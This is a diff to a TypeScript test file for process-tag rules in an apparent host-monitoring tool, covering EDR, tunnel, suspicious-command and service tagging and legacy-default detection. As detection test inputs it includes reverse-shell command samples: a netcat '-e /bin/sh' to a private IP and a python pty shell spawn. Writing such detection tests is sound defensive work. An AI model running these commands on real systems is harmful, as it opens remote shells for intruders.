@@ -14,11 +14,15 @@ import {
   type ProcessTagRule,
 } from './processTagRules.ts';
 
-test('default process tag rules match AV/EDR, security tools, tunnels, remote, services, and runtimes', () => {
+test('default process tag rules match AV/EDR, security tools, tunnels, remote, and services without language presets', () => {
   const compiled = compileProcessTagRules(DEFAULT_PROCESS_TAG_RULES);
 
   // Every built-in default rule compiles cleanly
   assert.equal(compiled.length, DEFAULT_PROCESS_TAG_RULES.length);
+  assert.equal(
+    DEFAULT_PROCESS_TAG_RULES.some((rule) => rule.category === 'runtime'),
+    false
+  );
 
   // Domestic & enterprise HIDS / EDR
   for (const sample of [
@@ -31,7 +35,7 @@ test('default process tag rules match AV/EDR, security tools, tunnels, remote, s
   ]) {
     const hits = matchProcessTags(sample, compiled);
     assert.equal(hits[0]?.id, 'builtin-hids', `expected HIDS match for ${sample.name}`);
-    assert.equal(hits[0]?.tone, 'danger');
+    assert.equal(hits[0]?.tone, 'purple');
   }
 
   // Suspicious commands
@@ -40,7 +44,7 @@ test('default process tag rules match AV/EDR, security tools, tunnels, remote, s
     compiled
   );
   assert.equal(suspicious[0]?.id, 'builtin-suspicious');
-  assert.equal(suspicious[0]?.tone, 'warn');
+  assert.equal(suspicious[0]?.tone, 'danger');
 
   const ncReverseShell = matchProcessTags(
     { name: 'nc', command: 'nc -e /bin/sh 10.0.0.1 4444' },
@@ -64,7 +68,7 @@ test('default process tag rules match AV/EDR, security tools, tunnels, remote, s
   );
   assert.deepEqual(
     burp.map((r) => r.id),
-    ['builtin-security-tools', 'builtin-java']
+    ['builtin-security-tools']
   );
 
   // Tunnels, remote control, VPN
@@ -125,30 +129,27 @@ test('default process tag rules match AV/EDR, security tools, tunnels, remote, s
     'Custom Suspicious'
   );
 
-  // Runtimes
+  const rabbitmq = matchProcessTags({ name: 'beam.smp', command: 'rabbitmq-server' }, compiled);
+  assert.deepEqual(
+    rabbitmq.map((r) => r.id),
+    ['builtin-middleware']
+  );
+
+  // Language runtimes stay untagged unless matched by a concrete service/tool rule
   const javaProc = matchProcessTags(
     { name: 'java', command: '/usr/lib/jvm/java-17/bin/java -Xmx2g -jar app.jar' },
     compiled
   );
-  assert.deepEqual(
-    javaProc.map((r) => r.label),
-    ['Java']
-  );
+  assert.deepEqual(javaProc, []);
 
   const nodeProc = matchProcessTags(
     { name: 'node', command: '/usr/local/bin/node server.js --port 3000' },
     compiled
   );
-  assert.deepEqual(
-    nodeProc.map((r) => r.label),
-    ['Node.js']
-  );
+  assert.deepEqual(nodeProc, []);
 
   const phpProc = matchProcessTags({ name: 'php-fpm', command: 'php-fpm: pool www' }, compiled);
-  assert.deepEqual(
-    phpProc.map((r) => r.label),
-    ['PHP']
-  );
+  assert.deepEqual(phpProc, []);
 
   const pyProc = matchProcessTags(
     { name: 'python3.11', command: '/usr/bin/python3.11 -m gunicorn app:app' },
@@ -156,17 +157,20 @@ test('default process tag rules match AV/EDR, security tools, tunnels, remote, s
   );
   assert.deepEqual(
     pyProc.map((r) => r.id),
-    ['builtin-python', 'builtin-web']
+    ['builtin-web']
   );
 
   const dotnetProc = matchProcessTags(
     { name: 'dotnet', command: 'dotnet /srv/api/WebApp.dll' },
     compiled
   );
-  assert.deepEqual(
-    dotnetProc.map((r) => r.label),
-    ['.NET']
-  );
+  assert.deepEqual(dotnetProc, []);
+
+  const rubyProc = matchProcessTags({ name: 'ruby', command: 'ruby script.rb' }, compiled);
+  assert.deepEqual(rubyProc, []);
+
+  const perlProc = matchProcessTags({ name: 'perl', command: 'perl script.pl' }, compiled);
+  assert.deepEqual(perlProc, []);
 
   // Benign system processes stay untagged
   const unrelated = matchProcessTags({ name: 'systemd', command: '/sbin/init' }, compiled);
@@ -180,15 +184,24 @@ test('default process tag rules match AV/EDR, security tools, tunnels, remote, s
   assert.deepEqual(benignArg, []);
 });
 
-test('multi-rule matches prioritize danger and warn tones ahead of runtime tags', () => {
+test('multi-rule matches prioritize danger and warn tones ahead of info and service tags', () => {
   const compiled = compileProcessTagRules(DEFAULT_PROCESS_TAG_RULES);
-  const matched = matchProcessTags(
+  const aliyun = matchProcessTags(
+    { name: 'AliYunDun', command: '/usr/local/aegis/aegis_client/AliYunDun' },
+    compiled
+  );
+  assert.deepEqual(
+    aliyun.map((r) => r.id),
+    ['builtin-hids', 'builtin-cloud']
+  );
+
+  const suspicious = matchProcessTags(
     { name: 'python3', command: 'python3 -c "import socket,pty; pty.spawn(\'/bin/sh\')"' },
     compiled
   );
   assert.deepEqual(
-    matched.map((r) => r.id),
-    ['builtin-suspicious', 'builtin-python']
+    suspicious.map((r) => r.id),
+    ['builtin-suspicious']
   );
 });
 
@@ -236,7 +249,7 @@ test('validateProcessTagPattern rejects empty and invalid regexes and compile sk
   );
 });
 
-test('normalizeProcessTagRules preserves empty user arrays, detects defaults and legacy v1 defaults', () => {
+test('normalizeProcessTagRules preserves empty user arrays, detects defaults and legacy v1/v2 defaults', () => {
   const defaults = cloneDefaultProcessTagRules();
   assert.equal(isDefaultProcessTagRules(defaults), true);
 
@@ -326,4 +339,88 @@ test('normalizeProcessTagRules preserves empty user arrays, detects defaults and
   const customizedLegacy = legacyV1.map((r) => ({ ...r }));
   customizedLegacy[0].enabled = false;
   assert.equal(isLegacyDefaultProcessTagRules(customizedLegacy), false);
+
+  const defaultsById = new Map(DEFAULT_PROCESS_TAG_RULES.map((r) => [r.id, r]));
+  const legacyV2: ProcessTagRule[] = [
+    defaultsById.get('builtin-hids')!,
+    defaultsById.get('builtin-suspicious')!,
+    defaultsById.get('builtin-security-tools')!,
+    defaultsById.get('builtin-tunnel')!,
+    defaultsById.get('builtin-remote')!,
+    defaultsById.get('builtin-vpn')!,
+    defaultsById.get('builtin-cloud')!,
+    defaultsById.get('builtin-web')!,
+    defaultsById.get('builtin-database')!,
+    defaultsById.get('builtin-container')!,
+    defaultsById.get('builtin-mail-file')!,
+    defaultsById.get('builtin-ops')!,
+    defaultsById.get('builtin-vm')!,
+    {
+      id: 'builtin-java',
+      label: 'Java',
+      pattern: '(?:^|[\\s/\\\\])java(?:w|ws)?(?:\\.exe)?(?:\\s|$)',
+      category: 'runtime',
+      tone: 'info',
+      caseSensitive: false,
+      enabled: true,
+      builtin: true,
+    },
+    {
+      id: 'builtin-php',
+      label: 'PHP',
+      pattern: '(?:^|[\\s/\\\\])php(?:[0-9.]+|-fpm|-cgi)?(?:\\.exe)?(?:[\\s:]|$)',
+      category: 'runtime',
+      tone: 'purple',
+      caseSensitive: false,
+      enabled: true,
+      builtin: true,
+    },
+    {
+      id: 'builtin-nodejs',
+      label: 'Node.js',
+      pattern: '(?:^|[\\s/\\\\])(?:node|nodejs|deno|bun)(?:\\.exe)?(?:\\s|$)',
+      category: 'runtime',
+      tone: 'success',
+      caseSensitive: false,
+      enabled: true,
+      builtin: true,
+    },
+    {
+      id: 'builtin-python',
+      label: 'Python',
+      pattern: '(?:^|[\\s/\\\\])python(?:[23](?:\\.[0-9]+)?|w)?(?:\\.exe)?(?:\\s|$)',
+      category: 'runtime',
+      tone: 'info',
+      caseSensitive: false,
+      enabled: true,
+      builtin: true,
+    },
+    {
+      id: 'builtin-dotnet',
+      label: '.NET',
+      pattern: '(?:^|[\\s/\\\\])(?:dotnet|w3wp|iisexpress|smsvchost)(?:\\.exe)?(?:\\s|$)',
+      category: 'runtime',
+      tone: 'purple',
+      caseSensitive: false,
+      enabled: true,
+      builtin: true,
+    },
+    {
+      id: 'builtin-middleware',
+      label: 'Middleware / MQ',
+      pattern:
+        '(?:^|[\\s/\\\\])(?:rabbitmq\\w*|kafka\\w*|zookeeper\\w*|beam\\.smp|ruby\\d*|perl\\d*)(?:\\.exe)?(?:[\\s:]|$)',
+      category: 'runtime',
+      tone: 'purple',
+      caseSensitive: false,
+      enabled: true,
+      builtin: true,
+    },
+  ];
+  assert.equal(isLegacyDefaultProcessTagRules(legacyV2), true);
+  assert.equal(isDefaultProcessTagRules(legacyV2), false);
+
+  const customizedLegacyV2 = legacyV2.map((r) => ({ ...r }));
+  customizedLegacyV2[0].enabled = false;
+  assert.equal(isLegacyDefaultProcessTagRules(customizedLegacyV2), false);
 });
